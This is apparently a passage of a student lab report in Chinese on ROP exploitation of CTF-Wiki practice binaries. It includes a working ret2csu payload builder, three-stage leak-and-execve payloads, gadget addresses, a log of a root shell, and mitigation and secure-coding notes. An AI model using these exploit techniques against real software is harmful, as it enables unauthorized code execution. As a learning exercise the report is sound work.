+<p>第一次进入 <code>csu_front</code> 时 <code>call [r12 + 0]</code>；之后 <code>rbx</code> 变为 1，与 <code>rbp</code> 相等，循环不成立，继续执行 <code>add rsp, 8</code>。因此 <code>csu_front</code> 之后要跳过：</p>
+<pre><code class="language-text">8 字节（add rsp, 8 跳过）
++ 6 × 8 字节（pop rbx/rbp/r12/r13/r14/r15）
+= 56 字节 = 0x38
+</code></pre>
+<p>然后才是 <code>last</code>（本次调用的返回地址）。少一个字节都会导致 <code>ret</code> 落到错误位置。</p>
+<h3>4.4 三阶段利用</h3>
+<p>由于一次 csu 调用只能控制 <code>rdx/rsi/edi</code> 和一个间接调用目标，且调用后程序会返回到我们指定的地址，最自然的做法是“每次调用后返回 <code>main</code>，重新触发 <code>read</code>”：</p>
+<table>
+<thead>
+<tr>
+<th>阶段</th>
+<th>调用</th>
+<th>参数</th>
+<th>目的</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td><code>write</code></td>
+<td><code>rdi=1, rsi=write_got, rdx=8</code></td>
+<td>泄漏 <code>write</code> 的 libc 地址</td>
+</tr>
+<tr>
+<td>2</td>
+<td><code>read</code></td>
+<td><code>rdi=0, rsi=bss, rdx=16</code></td>
+<td>把 <code>execve</code> 地址与 <code>/bin/sh</code> 写入 <code>.bss</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>execve</code></td>
+<td><code>rdi=bss+8, rsi=0, rdx=0</code></td>
+<td>执行 <code>execve("/bin/sh", NULL, NULL)</code></td>
+</tr>
+</tbody>
+</table>
+<h4>4.4.1 阶段 1：泄漏 write</h4>
+<p>调用参数：</p>
+<pre><code class="language-text">r12 = write@got   → call [write@got] = write
+r13 = 8           → rdx = 8
+r14 = write@got   → rsi = write@got
+r15 = 1           → rdi = 1
+</code></pre>
+<p>payload：</p>
+<pre><code class="language-python">csu(0, 1, write_got, 8, write_got, 1, main)
+</code></pre>
+<p><code>write(1, write_got, 8)</code> 把 8 字节的 <code>write</code> 地址写到 stdout；返回 <code>main</code> 后再次打印 <code>Hello, World</code> 并进入 <code>read</code>。</p>
+<h4>4.4.2 阶段 2：写入 execve 与 /bin/sh</h4>
+<p>调用：</p>
+<pre><code class="language-text">r12 = read@got    → call [read@got] = read
+r13 = 16          → rdx = 16
+r14 = bss         → rsi = bss
+r15 = 0           → rdi = 0
+</code></pre>
+<p>payload：</p>
+<pre><code class="language-python">csu(0, 1, read_got, 16, bss, 0, main)
+</code></pre>
+<p>随后发送 16 字节：</p>
+<pre><code class="language-text">[bss + 0x00] p64(execve_addr)
+[bss + 0x08] &quot;/bin/sh\x00&quot;
+</code></pre>
+<h4>4.4.3 阶段 3：执行 execve</h4>
+<p>调用：</p>
+<pre><code class="language-text">r12 = bss          → call [bss] = execve
+r13 = 0            → rdx = 0
+r14 = 0            → rsi = 0
+r15 = bss + 8      → rdi = &quot;/bin/sh&quot;
+</code></pre>
+<p>payload：</p>
+<pre><code class="language-python">csu(0, 1, bss, 0, 0, bss + 8, main)
+</code></pre>
+<p><code>execve("/bin/sh", NULL, NULL)</code> 成功后会替换当前进程，不再返回。</p>
+<h3>4.5 完整 csu 构造函数</h3>
+<pre><code class="language-python">OFFSET = 0x80 + 8       # 136
+CSU_FRONT = 0x400600
+CSU_END = 0x40061A
+
+def csu(rbx, rbp, r12, r13, r14, r15, last):
+    return flat(
+        b&quot;A&quot; * OFFSET,
+        p64(CSU_END),
+        p64(rbx), p64(rbp), p64(r12), p64(r13), p64(r14), p64(r15),
+        p64(CSU_FRONT),
+        b&quot;B&quot; * 0x38,
+        p64(last),
+    )
+</code></pre>
+<p>单次 payload 长度为：</p>
+<pre><code class="language-text">136（填充）+ 8（csu_end）+ 48（6 个参数）+ 8（csu_front）
++ 56（0x38 收尾）+ 8（last）= 264 字节
+</code></pre>
+<p><code>read</code> 一次最多读 512 字节，264 字节完全足够，且不需要换行符。</p>
+<h3>4.6 地址计算与运行结果</h3>
+<p>Docker（glibc 2.31）实测：</p>
+<pre><code class="language-text">write@got = 0x601018, read@got = 0x601020, main = 0x400587, bss = 0x601040
+libc: write=0x10e280 execve=0xe3170
+泄漏 write = 0x7fffff6e6280
+libc_base = 0x7fffff5d8000 (页对齐: True)
+execve    = 0x7fffff6bb170
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
+</code></pre>
+<p>计算过程：</p>
+<pre><code class="language-text">libc_base = 0x7fffff6e6280 - 0x10e280 = 0x7fffff5d8000
+execve    = 0x7fffff5d8000 + 0xe3170 = 0x7fffff6bb170
+</code></pre>
+<h3>4.7 为什么用 execve 而不是 system</h3>
+<ul>
+<li><code>system</code> 内部会 <code>fork</code>/<code>execve("/bin/sh", "-c", cmd)</code>，依赖环境变量与合法的栈布局；本题经过多次 <code>read</code>/<code>write</code> 调用后栈上缺少稳定的环境指针，且 64 位 <code>system</code> 内部可能使用 <code>movaps</code>，对 16 字节栈对齐敏感，容易在 <code>system</code> 内部崩溃。</li>
+<li><code>execve</code> 是 libc 的直接系统调用封装，只需要 <code>filename/argv/envp</code> 三个参数，不依赖环境变量，控制链更短、更稳定。</li>
+<li>本题的程序本身没有 <code>"/bin/sh"</code> 字符串，<code>execve</code> 方案顺便把字符串写进 <code>.bss</code>，不需要再搜索 libc 中的字符串。</li>
+</ul>
+<h3>4.8 与 32 位 ret2libc 的对比</h3>
+<table>
+<thead>
+<tr>
+<th>维度</th>
+<th>32 位 ret2libc</th>
+<th>64 位 ret2csu</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>参数传递</td>
+<td>栈</td>
+<td>寄存器 <code>rdi/rsi/rdx</code></td>
+</tr>
+<tr>
+<td>关键难点</td>
+<td>构造 cdecl 栈帧</td>
+<td>缺少 <code>pop rdx; ret</code></td>
+</tr>
+<tr>
+<td>解决方式</td>
+<td>直接 <code>system@plt</code> 或 <code>gets</code> 写字符串</td>
+<td><code>__libc_csu_init</code> 通用 gadget</td>
+</tr>
+<tr>
+<td>泄漏方式</td>
+<td><code>puts(puts@got)</code></td>
+<td><code>write(1, write@got, 8)</code></td>
+</tr>
+<tr>
+<td>最终调用</td>
+<td><code>system("/bin/sh")</code></td>
+<td><code>execve("/bin/sh", 0, 0)</code></td>
+</tr>
+<tr>
+<td>栈对齐</td>
+<td>不敏感</td>
+<td>敏感，需控制 <code>rsp</code></td>
+</tr>
+</tbody>
+</table>
+<h3>4.9 进一步利用的可能性</h3>
+<ul>
+<li><strong>one_gadget</strong>：泄漏 libc 后直接跳到 <code>execve("/bin/sh", ...)</code> 的 one-gadget，省略第三阶段；但约束条件较多。</li>
+<li><strong>ret2dlresolve</strong>：在 64 位下伪造 <code>Elf64_Rela</code>/<code>Elf64_Sym</code>，解析 <code>system</code> 并调用；不需要泄漏 libc。</li>
+<li><strong>SROP</strong>：用 <code>sigreturn</code> 设置全套寄存器，适合缺少 gadget 的场景。</li>
+<li><strong>栈迁移</strong>：<code>leave; ret</code> 把栈迁到 <code>.bss</code>，在空间不足时构造更长的链。</li>
+</ul>
+<p>这些方向都建立在“控制返回地址 + 控制寄存器 + 控制内存”这三个基本能力之上，与本次 ret2csu 的思路一致。</p>
+<hr>
+<h2>5 防护机制对照与绕过分析</h2>
+<table>
+<thead>
+<tr>
+<th>案例</th>
+<th>NX</th>
+<th>ASLR</th>
+<th>PIE</th>
+<th>Canary</th>
+<th>RELRO</th>
+<th>绕过关键</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>ret2text</td>
+<td>开</td>
+<td>开</td>
+<td>关</td>
+<td>无</td>
+<td>Partial</td>
+<td>复用 <code>.text</code> 中现成的 <code>system("/bin/sh")</code> 序列</td>
+</tr>
+<tr>
+<td>ret2shellcode</td>
+<td>关*</td>
+<td>开</td>
+<td>关</td>
+<td>无</td>
+<td>Partial</td>
+<td><code>.bss</code> 可执行（旧内核语义）</td>
+</tr>
+<tr>
+<td>ret2syscall</td>
+<td>开</td>
+<td>开</td>
+<td>关</td>
+<td>无</td>
+<td>Partial</td>
+<td>静态二进制中的 <code>pop/int 0x80</code> gadget</td>
+</tr>
+<tr>
+<td>ret2libc1</td>
+<td>开</td>
+<td>开</td>
+<td>关</td>
+<td>无</td>
+<td>Partial</td>
+<td>固定 <code>system@plt</code> + 固定 <code>/bin/sh</code></td>
+</tr>
+<tr>
+<td>ret2libc2</td>
+<td>开</td>
+<td>开</td>
+<td>关</td>
+<td>无</td>
+<td>Partial</td>
+<td><code>gets</code> 写 <code>buf2</code>，再 <code>system(buf2)</code></td>
+</tr>
+<tr>
+<td>ret2libc3</td>
+<td>开</td>
+<td>开</td>
+<td>关</td>
+<td>无</td>
+<td>Partial</td>
+<td><code>puts@got</code> 泄漏 libc 基址</td>
+</tr>
+<tr>
+<td>ret2csu</td>
+<td>开</td>
+<td>开</td>
+<td>关</td>
+<td>无</td>
+<td>Partial</td>
+<td><code>write@got</code> 泄漏 + csu 通用 gadget</td>
+</tr>
+</tbody>
+</table>
+<p>* ret2shellcode 的 NX 状态取决于内核是否实现 <code>READ_IMPLIES_EXEC</code>；二进制本身请求了可执行栈，<code>.bss</code> 并不是天然的 RWX 段。</p>
+<p>从防御角度看，这些案例分别被以下机制阻断：</p>
+<ul>
+<li><strong>Canary</strong>：所有 <code>gets</code>/<code>read</code> 溢出在覆盖返回地址前都会破坏金丝雀，<code>__stack_chk_fail</code> 直接终止；本题全部未开启。</li>
+<li><strong>PIE</strong>：ret2text 的 <code>0x0804863a</code>、ret2libc1 的 <code>system@plt</code> 都会随机化；需要先泄漏代码基址。</li>
+<li><strong>Full RELRO</strong>：GOT 只读，ret2libc3/ret2csu 的“读 GOT 泄漏”仍然可行（读不受影响），但“写 GOT 劫持”会被阻断。</li>
+<li><strong>NX</strong>：ret2shellcode 失效；需要 ROP、<code>mprotect</code> 或 JIT 喷射。</li>
+<li><strong>CET / Shadow Stack</strong>：<code>ret</code> 的目标必须与 <code>call</code> 压入的返回地址匹配，传统 ROP 链会失败；需要转向 JOP/COP 或数据导向攻击。</li>
+<li><strong>seccomp</strong>：即使拿到 <code>execve</code>，也可能被过滤；需要 <code>open/read/write</code> 的 ORW 链。</li>
+</ul>
+<p>安全编码建议：禁用 <code>gets</code>，使用 <code>fgets</code>/<code>read</code> 并检查长度；编译时开启 <code>-fstack-protector-strong</code>、<code>-fPIE -pie</code>、<code>-Wl,-z,relro,-z,now</code>、<code>-z noexecstack</code>；对输入长度做严格校验。</p>
+<hr>
+<h2>6 问题排查与工程细节</h2>
+<h3>6.1 ret2syscall 二进制不完整</h3>
+<p>仓库中最初的 <code>binaries/ret2syscall</code> 只有 272192 字节，<code>readelf</code> 报 “missing section headers”，<code>ROPgadget</code> 无法正常枚举 gadget。对照 CTF-Wiki 官方 <code>rop</code> 二进制（735740 字节）后确认是下载不完整。处理方式：</p>
+<ol>
+<li>保留原文件到 <code>binaries/legacy/ret2syscall.broken</code>；</li>
+<li>从 CTF-Wiki <code>ctf-challenges</code> 仓库重新获取官方 <code>rop</code>，命名为 <code>ret2syscall</code>；</li>
+<li>用 <code>elf.read()</code> 校验 <code>pop eax; ret</code>、<code>pop edx; pop ecx; pop ebx; ret</code>、<code>int 0x80</code> 与 <code>/bin/sh</code> 的字节，再运行 exploit。</li>
+</ol>
+<h3>6.2 Apple Silicon 下 gdb 无法读取 32 位寄存器</h3>
+<p>在 Docker（<code>linux/amd64</code>，Apple Silicon）中执行 gdb，任意 <code>info registers</code> 都返回：</p>
+<pre><code class="language-text">Couldn't get registers: Input/output error.
+</code></pre>
+<p>原因是 32 位程序由 qemu 用户态模拟执行，qemu 对 <code>ptrace</code> 的寄存器读写支持不完整，不是权限或 gdb 安装问题。解决方式：把 gdb 调试放到原生 x86_64 Linux（云主机）上完成；偏移测量结果与容器内 exploit 的实际偏移一致（112/104），说明结论可信。</p>
+<h3>6.3 ret2shellcode 在容器内失败</h3>
+<p>容器内直接运行 ret2shellcode 会在 <code>ret</code> 到 <code>buf2</code> 后立即 SIGSEGV；<code>/proc/self/maps</code> 显示 <code>buf2</code> 所在段为 <code>rw-p</code>。在原生 Linux 上用 <code>setarch -X</code> 打开 <code>READ_IMPLIES_EXEC</code> 后成功。结论：这是 qemu 用户态与内核 personality 的差异，不是 payload 错误。脚本保留 <code>--compat</code> 开关，并在报告中明确标注运行环境。</p>
+<h3>6.4 ret2libc3 第二阶段偏移</h3>
+<p>最初按 112 构造第二阶段，程序在 <code>system</code> 前崩溃；gdb 连续两次命中断点后看到 <code>1st offset=112</code>、<code>2nd offset=104</code>。原因在 3.6.3 已述：<code>and esp, -16</code> 使第二次进入 <code>main</code> 时 <code>buf</code> 与 <code>ebp</code> 的距离缩短 8 字节。改用 104 后成功。</p>
+<h3>6.5 ret2libc2 方案 A 的栈布局</h3>
+<p>最初只写了 <code>[gets][system][buf2]</code>，少了 system 的参数槽，导致 <code>system</code> 读取到错误指针。补成 <code>[gets][system][buf2][buf2]</code> 后成功；这也说明“用 ret 进入函数”与“用 call 进入函数”的栈布局差异必须显式建模。</p>
+<h3>6.6 libc 版本匹配</h3>
+<p>ret2libc3 与 ret2csu 都必须使用<strong>运行时实际加载的 libc</strong> 的偏移。脚本通过 <code>ELF("/lib32/libc.so.6")</code> 与 <code>ELF("/lib/x86_64-linux-gnu/libc.so.6")</code> 动态读取，而不是硬编码博客中的旧版本偏移。容器（2.31）与云主机（2.35）的日志数值不同，但方法一致。</p>
+<hr>
+<h2>7 总结</h2>
+<p>本实验从最简单的“覆盖返回地址跳到后门”开始，逐步过渡到“复用 PLT”“构造系统调用”“泄漏 libc 基址”，最后在 64 位下用 <code>__libc_csu_init</code> 解决“缺少 <code>pop rdx</code>”的问题。核心收获可以归纳为三点：</p>
+<ol>
+<li><strong>ROP 的本质是控制流与数据流的组合</strong>：返回地址决定“下一步执行哪里”，栈上的布局决定“函数看到什么参数”。32 位靠栈，64 位靠寄存器，但建模方法相同。</li>
+<li><strong>偏移和地址必须动态验证</strong>：源码里的 <code>char buf[100]</code> 不等于偏移 100；编译器填充、<code>and esp, -16</code>、二次进入函数都会改变布局。gdb 断点 + 字节校验是最可靠的手段。</li>
+<li><strong>保护机制决定利用路径</strong>：NX 把“写代码”变成“拼 gadget”，ASLR 把“固定地址”变成“先泄漏”，PIE 把“代码地址”也随机化，Canary 则直接切断“覆盖返回地址”这条路。理解每一层保护，才能解释 payload 为什么长这样。</li>
+</ol>
+<p>附加题的 ret2csu 让我第一次完整地把“通用 gadget + 三阶段内存布局 + libc 泄漏”串起来；相比直接背 payload，更重要的是理解 <code>rbx/rbp</code> 的循环约束、<code>0x38</code> 填充的来源，以及为什么 <code>execve</code> 比 <code>system</code> 更稳。这些细节也是 CTF 中区分“能打通”和“讲得清楚”的关键。</p>
+<hr>
+<h2>8 参考文献</h2>
+<ol>
+<li>CTF-Wiki. <em>ret2text / ret2shellcode / ret2syscall / ret2libc</em>. <a href="https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/">https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/</a></li>
+<li>CTF-Wiki. <em>中级 ROP（ret2csu）</em>. <a href="https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/medium-rop/">https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/medium-rop/</a></li>
+<li>CTF-Wiki. <em>ctf-challenges 题目仓库</em>. <a href="https://github.com/ctf-wiki/ctf-challenges">https://github.com/ctf-wiki/ctf-challenges</a></li>
+<li>HITCON Training. <em>level5 / ret2csu</em>. <a href="https://github.com/scwuaptx/HITCON-Training">https://github.com/scwuaptx/HITCON-Training</a></li>
+<li>pwntools Documentation. <a href="https://docs.pwntools.com/">https://docs.pwntools.com/</a></li>
+<li>System V Application Binary Interface, AMD64 Architecture Processor Supplement.</li>
+<li>Linux <code>elf_read_implies_exec</code> / <code>READ_IMPLIES_EXEC</code> 相关内核实现（<code>arch/x86/include/asm/elf.h</code>）。</li>
+</ol>
+<hr>
+<h2 class="page-break">附录 A　目录结构</h2>
+<pre><code class="language-text">experiment2A/
+├── Dockerfile                     # Ubuntu 20.04 + gcc-multilib + pwntools
+├── binaries/                      # 7 个题目二进制
+│   ├── ret2text  ret2shellcode  ret2syscall
+│   ├── ret2libc1 ret2libc2 ret2libc3
+│   └── level5
+├── src/solution/
+│   ├── common.py                  # 公共参数与 shell 验证
+│   ├── exp_ret2text.py
+│   ├── exp_ret2shellcode.py
+│   ├── exp_ret2syscall.py
+│   ├── exp_ret2libc1.py
+│   ├── exp_ret2libc2.py           # --scheme a|b
+│   ├── exp_ret2libc3.py           # --off2 104
+│   ├── exp_ret2csu.py             # 附加题
+│   ├── static_report.py           # checksec/符号/gadget/libc 证据
+│   ├── gdb_offsets.sh             # gdb 动态偏移测量
+│   ├── collect_evidence.sh        # 一键复现
+│   └── source/                    # 官方 C 源码（带出处）
+├── evidence/                      # 真实运行日志与静态分析输出
+├── docs/report.md                 # 本报告
+├── docs/report.pdf                # 打印版
+└── docs/demo.mp4                  # 演示视频（43 秒，7 个案例）
+</code></pre>
+<h2>附录 B　复现方法</h2>
+<pre><code class="language-bash"># 构建镜像
+cd experiment2A
+docker build --platform linux/amd64 -t sss-lab2a .
+
+# 进入容器
+docker run --rm -it --platform linux/amd64 \
+  -v &quot;$PWD&quot;:/pwn -w /pwn sss-lab2a
+
+# 单个案例
+cd src/solution
+python3 exp_ret2text.py --cmd 'echo PWNED; id'
+
+# 全部案例（ret2shellcode 需 --compat 与原生内核语义）
+bash collect_evidence.sh
+</code></pre>
+<p>在原生 x86_64 Linux 上，ret2shellcode 使用：</p>
+<pre><code class="language-bash">python3 exp_ret2shellcode.py --compat --cmd 'echo PWNED; id'
+</code></pre>
+<h2>附录 C　地址与偏移速查表</h2>
+<table>
+<thead>
+<tr>
+<th>项目</th>
+<th>地址 / 偏移</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>基础题返回地址偏移</td>
+<td><code>112</code>（<code>0x70</code>）</td>
+</tr>
+<tr>
+<td>ret2text 目标</td>
+<td><code>0x0804863a</code></td>
+</tr>
+<tr>
+<td>ret2shellcode <code>buf2</code></td>
+<td><code>0x0804a080</code></td>
+</tr>
+<tr>
+<td>ret2syscall <code>pop eax; ret</code></td>
+<td><code>0x080bb196</code></td>
+</tr>
+<tr>
+<td>ret2syscall <code>pop edx; pop ecx; pop ebx; ret</code></td>
+<td><code>0x0806eb90</code></td>
+</tr>
+<tr>
+<td>ret2syscall <code>int 0x80</code></td>
+<td><code>0x08049421</code></td>
+</tr>
+<tr>
+<td>ret2syscall <code>/bin/sh</code></td>
+<td><code>0x080be408</code></td>
+</tr>
+<tr>
+<td>ret2libc1 <code>system@plt</code></td>
+<td><code>0x08048460</code></td>
+</tr>
+<tr>
+<td>ret2libc1 <code>/bin/sh</code></td>
+<td><code>0x08048720</code></td>
+</tr>
+<tr>
+<td>ret2libc2 <code>gets@plt</code> / <code>system@plt</code> / <code>buf2</code></td>
+<td><code>0x08048460</code> / <code>0x08048490</code> / <code>0x0804a080</code></td>
+</tr>
+<tr>
+<td>ret2libc2 <code>pop ebx; ret</code></td>
+<td><code>0x0804843d</code></td>
+</tr>
+<tr>
+<td>ret2libc3 <code>puts@plt</code> / <code>puts@got</code> / <code>main</code></td>
+<td><code>0x08048460</code> / <code>0x0804a018</code> / <code>0x08048618</code></td>
+</tr>
+<tr>
+<td>ret2libc3 第二阶段偏移</td>
+<td><code>104</code>（<code>0x68</code>）</td>
+</tr>
+<tr>
+<td>level5 溢出偏移</td>
+<td><code>136</code>（<code>0x88</code>）</td>
+</tr>
+<tr>
+<td>level5 <code>csu_end</code> / <code>csu_front</code></td>
+<td><code>0x40061a</code> / <code>0x400600</code></td>
+</tr>
+<tr>
+<td>level5 <code>write@got</code> / <code>read@got</code> / <code>bss</code></td>
+<td><code>0x601018</code> / <code>0x601020</code> / <code>0x601040</code></td>
+</tr>
+</tbody>
+</table>
+</body>
+</html>
